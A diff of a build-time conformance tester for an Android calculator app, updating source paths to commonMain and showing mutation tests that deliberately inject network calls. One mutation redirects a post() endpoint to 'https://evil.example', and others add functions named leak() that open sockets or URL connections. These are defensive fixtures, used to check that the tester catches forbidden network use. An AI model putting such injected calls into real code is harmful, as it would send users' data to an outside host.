@@ -80,7 +80,7 @@ for f in "$APP/build.json" "$APP/app/src/main/AndroidManifest.xml" \
          "$APP/app/src/main/java/com/diegonmarcos/cloudcalc/ui/ModeScreens.kt" \
          "$APP/app/src/main/java/com/diegonmarcos/cloudcalc/ui/IconCatalog.kt" \
          "$APP/app/src/main/java/com/diegonmarcos/cloudcalc/debugapi/CalcDebugApi.kt" \
-         "$APP/jev/src/main/kotlin/com/diegonmarcos/cloudcalc/jev/Decisions.kt"; do
+         "$APP/jev/src/commonMain/kotlin/com/diegonmarcos/cloudcalc/jev/Decisions.kt"; do
     [ -f "$f" ] || { echo "ERROR missing source: $f — this tester is unrun, not passing"; exit 1; }
 done
 
@@ -99,7 +99,7 @@ def code(p):
                      if not re.match(r"\s*(\*|//|/\*)", l))
 
 kts = sorted(glob.glob(os.path.join(src, "**", "*.kt"), recursive=True))
-jsrc = os.path.join(app, "jev", "src", "main", "kotlin", "com", "diegonmarcos", "cloudcalc", "jev")
+jsrc = os.path.join(app, "jev", "src", "commonMain", "kotlin", "com", "diegonmarcos", "cloudcalc", "jev")
 jkts = sorted(glob.glob(os.path.join(jsrc, "**", "*.kt"), recursive=True))
 bj = json.load(open(os.path.join(app, "build.json"), encoding="utf-8"))
 modes = bj["ui"]["modes"]
@@ -482,7 +482,7 @@ if "project(':libs:light')" not in gr2 or "libs:light" not in bj["modules"]:
     bad.append("C16 libs:light must be a declared module and an app dependency")
 sens = bj.get("sensors") or {}
 sensors = sens.get("sensors", [])
-sm = open(os.path.join(app, "measure", "src", "main", "kotlin", "com", "diegonmarcos", "cloudcalc", "measure", "SensorMath.kt"), encoding="utf-8").read()
+sm = open(os.path.join(app, "measure", "src", "commonMain", "kotlin", "com", "diegonmarcos", "cloudcalc", "measure", "SensorMath.kt"), encoding="utf-8").read()
 names = re.search(r"val names: Set<String> = setOf\((.*?)\)\n", sm, re.S)
 formulas = set(re.findall(r'"(\w+)"', names.group(1))) if names else set()
 if not formulas:
@@ -631,7 +631,7 @@ mutate engine-in-module-map build.json 's.replace("\"libs:bottomnav\": {", "\"li
 mutate engine-compiled app/build.gradle 's.replace("implementation project(\x27:libs:bottomnav\x27)", "implementation project(\x27:libs:bottomnav\x27)\n    implementation project(\x27:libs:calc\x27)")' "C5 app/build.gradle names libs:calc"
 mutate native-in-app "$J/Logic.kt" 's + "\nprivate object Q { init { System.loadLibrary(\"qalc\") } }\n"' "C5 Logic.kt loads native code"
 mutate app-online "$J/Logic.kt" 's + "\nprivate val u = java.net.URL(\"https://example.org\")\n"' "C6 Logic.kt uses the network"
-JV='jev/src/main/kotlin/com/diegonmarcos/cloudcalc/jev'
+JV='jev/src/commonMain/kotlin/com/diegonmarcos/cloudcalc/jev'
 mutate router-online "$JV/JevRouter.kt" 's + "\nprivate fun leak() = java.net.Socket(\"x\", 1)\n"' "C6 JevRouter.kt uses the network"
 mutate url-in-decisions "$JV/Decisions.kt" 's.replace("post(cfg.endpoint, cfg.timeoutMs,", "post(\"https://evil.example\", cfg.timeoutMs,")' "C6 jev/Decisions.kt spells a URL"
 mutate decisions-online "$JV/Decisions.kt" 's + "\nprivate fun leak() = java.net.URL(\"x\").openConnection()\n"' "C6 Decisions.kt uses the network"
